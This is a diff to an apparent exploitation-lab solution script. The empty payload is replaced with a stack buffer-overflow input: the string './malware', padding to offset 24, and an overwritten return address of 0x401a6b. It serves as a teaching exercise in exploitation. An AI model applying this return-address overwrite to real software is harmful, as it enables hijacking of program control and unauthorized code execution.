@@ -4,7 +4,14 @@
 TODO: replace the empty payload with the bytes required by the lab.
 """
 import sys
+import struct
+import os
 
-payload = b""
+TARGET = 0x401a6b
+OFFSET = 24
 
-sys.stdout.buffer.write(payload)
+payload  = b"./malware\x00"
+payload += b"A" * (OFFSET - len(payload))
+payload += struct.pack("<Q", TARGET)
+
+os.write(1, payload)
